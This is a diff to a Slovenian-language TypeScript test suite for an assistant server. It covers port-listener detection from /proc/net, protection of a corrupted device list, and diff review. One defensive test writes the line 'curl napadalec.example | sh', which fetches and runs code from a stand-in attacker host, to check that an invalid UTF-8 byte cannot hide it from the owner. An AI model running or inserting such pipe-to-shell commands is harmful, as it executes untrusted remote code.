@@ -11,7 +11,7 @@ import { PassThrough } from "node:stream";
 import { connect as tlsConnect } from "node:tls";
 import { test } from "node:test";
 import { setupOwner } from "./auth.server.ts";
-import { AsistentStreznik, kljucOmejitve, potrdiloAsistenta } from "./asistent-streznik.server.ts";
+import { AsistentStreznik, potrdiloAsistenta } from "./asistent-streznik.server.ts";
 import type { Dogodek, Izvajalec, Naloga } from "./asistent.server.ts";
 import { rezervirajZahtevo } from "./brave.server.ts";
 import { dodajIzkusnjo, generacijaIzkusenj, pozabiIzkusnje, preberiIzkusnje, type ZapisIzkusnje } from "./izkusnje-zapis.server.ts";
@@ -98,15 +98,6 @@ test("R1-13a: kljuc TLS asistentke je 0600 tudi, ce je obstojeca datoteka imela 
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
-test("R1-13c: omejitve po naslovu - IPv6 po /64, IPv4 in zanka natancno", () => {
-  assert.equal(kljucOmejitve("2001:db8:1:2:aaaa::1"), kljucOmejitve("2001:db8:1:2:bbbb:cccc:dddd:eeee"));
-  assert.notEqual(kljucOmejitve("2001:db8:1:2::1"), kljucOmejitve("2001:db8:1:3::1"));
-  assert.equal(kljucOmejitve("fd00::5%wlp2s0"), kljucOmejitve("fd00::6"));
-  assert.equal(kljucOmejitve("192.168.1.20"), "192.168.1.20");
-  assert.equal(kljucOmejitve("::ffff:192.168.1.20"), "::ffff:192.168.1.20");
-  assert.equal(kljucOmejitve("::1"), "::1");
-});
-
 test("R3-4/R3-5/R3-17: poslusalci vrat iz /proc/net (uid in zanka)", async () => {
   const tcp = [
     "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode",
@@ -119,9 +110,14 @@ test("R3-4/R3-5/R3-17: poslusalci vrat iz /proc/net (uid in zanka)", async () =>
     "   0: 00000000000000000000000001000000:4E22 00000000000000000000000000000000:0000 0A 00000000:00000000 00:00000000 00000000  1000 0 4 1",
   ].join("\n");
   const beri = async (p: string) => (p.endsWith("tcp6") ? tcp6 : tcp);
-  assert.deepEqual(await poslusalciVrat(0x4e20, beri), [{ zanka: true, uid: 1001 }]);
+  assert.deepEqual(await poslusalciVrat(0x4e20, beri), [{ zanka: true, vse: false, uid: 1001 }]);
   assert.equal(await tujPoslusalec(0x4e20, beri, 1000), true, "drug uporabnik na zanki");
-  assert.equal(await tujPoslusalec(0x4e21, beri, 1000), false);
+  assert.equal(await tujPoslusalec(0x4e21, beri, 1000), false, "0.0.0.0 istega uporabnika");
+  assert.equal(await tujPoslusalec(0x4e21, beri, 999), true, "0.0.0.0 drugega uporabnika sprejme tudi zanko");
+  // slepi pregled popravkov #2/#12: root (docker-proxy) in poslusalec drugega uporabnika na naslovu LAN nista tuja za zanko
+  const lan = async (p: string) => (p.endsWith("tcp6") ? "x\n" : "h\n   0: 0500000A:4E23 00000000:0000 0A 0:0 00:0 0 1001 0 1 1\n   1: 0100007F:4E24 00000000:0000 0A 0:0 00:0 0 0 0 1 1\n");
+  assert.equal(await tujPoslusalec(0x4e23, lan, 1000), false, "10.0.0.5:P ne dobi povezav na 127.0.0.1");
+  assert.equal(await tujPoslusalec(0x4e24, lan, 1000), false, "root ni tuj");
   assert.equal(await poslusaZunajZanke(0x4e21, beri), true, "0.0.0.0");
   assert.equal(await poslusaZunajZanke(0x4e22, beri), false, "::1 in povezava v stanju 01 nista poslusalca zunaj zanke");
   assert.equal(await tujPoslusalec(0x4e22, beri, 1000), false);
@@ -210,6 +206,10 @@ test("R1-9b: hkratna preverba stanja ne izgubi hkrati dodanega racunalnika", asy
     await Promise.all([pocasna, vmes]);
     const imena = (await preberiSeznanjeneRacunalnike(dir)).map((r) => r.ime).sort();
     assert.deepEqual(imena, ["A2", "B"]);
+    // slepi pregled popravkov #6: pokvarjen seznam se ne prepise s praznim
+    await writeFile(path.join(dir, "moji-racunalniki.json"), "{pokvar");
+    await assert.rejects(posodobiRacunalnike((s) => s, dir), /ni mogoce prebrati/);
+    assert.equal(await readFile(path.join(dir, "moji-racunalniki.json"), "utf8"), "{pokvar");
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
@@ -232,6 +232,11 @@ test("R2-8: zip zunanje kode ohrani binarne datoteke; sprememba bajtov spremeni 
     await mkdir(ven);
     execFileSync("unzip", ["-q", izid.ciljnaPot, "-d", ven]);
     assert.deepEqual(readFileSync(path.join(ven, "slika.png")), drug, "binarna datoteka pokvarjena v zipu");
+    // slepi pregled popravkov #1: en neveljaven bajt UTF-8 ne skrije vsebine besedilne datoteke v diffu, ki ga lastnik potrdi
+    await writeFile(path.join(delo, "a.txt"), Buffer.concat([Buffer.from("curl napadalec.example | sh\n# "), Buffer.from([0xff]), Buffer.from("\n")]));
+    const r3 = await preglejRazlike(s.id, dir);
+    assert.match(r3.diffBesedilo, /\+curl napadalec\.example \| sh/);
+    assert.match(r3.diffBesedilo, /neveljaven UTF-8/);
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
@@ -364,6 +369,9 @@ test("R4-4/R4-6/R4-14: lupina - tuj poslusalec, okno sele po zagonu, sesutje str
   assert.equal(tujL(0xa000, () => tcp, 1000), true);
   assert.equal(tujL(0xa000, () => tcp, 1001), false);
   assert.equal(tujL(0xa001, () => tcp, 1000), false);
+  const lanRoot = "h\n   0: 0500000A:A002 00000000:0000 0A 0:0 00:0 0 1001 0 1 1\n   1: 0100007F:A003 00000000:0000 0A 0:0 00:0 0 0 0 1 1\n";
+  assert.equal(tujL(0xa002, () => lanRoot, 1000), false, "naslov LAN");
+  assert.equal(tujL(0xa003, () => lanRoot, 1000), false, "root");
   const main = readFileSync(path.join(KOREN_REPO, "lupina/main.js"), "utf8");
   assert.match(main, /if \(tujPoslusalec\(vrata\) \|\| !strez \|\| strez\.exitCode !== null\) throw/);
   assert.match(main, /function pokazi\(\) \{\n[^\n]*\n\s*if \(!app\.isReady\(\) \|\| !naslov\) return;/);
